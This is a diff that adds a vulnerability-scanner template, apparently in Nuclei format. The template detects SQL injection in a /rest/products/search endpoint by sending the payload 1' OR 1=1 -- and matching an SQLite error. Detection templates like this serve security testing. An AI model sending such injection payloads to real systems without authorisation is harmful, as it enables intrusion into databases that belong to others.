@@ -1,0 +1,21 @@
+id: probe-17b8c3956404
+info:
+  name: SQL Injection Vulnerability in /rest/products/search
+  author: probe
+  severity: high
+  description: The application is vulnerable to SQL injection as evidenced by the error message indicating an incomplete input in the SQL query when attempting to inject a malicious payload. This suggests that user input is not properly sanitized before being used in SQL queries.
+  tags: owasp,a03-2021-injection,probe
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/rest/products/search?q=1%27%20OR%201%3D1%20--"
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 500
+      - type: word
+        part: body
+        words:
+          - "Error: SQLITE_ERROR: incomplete input"
+        condition: and
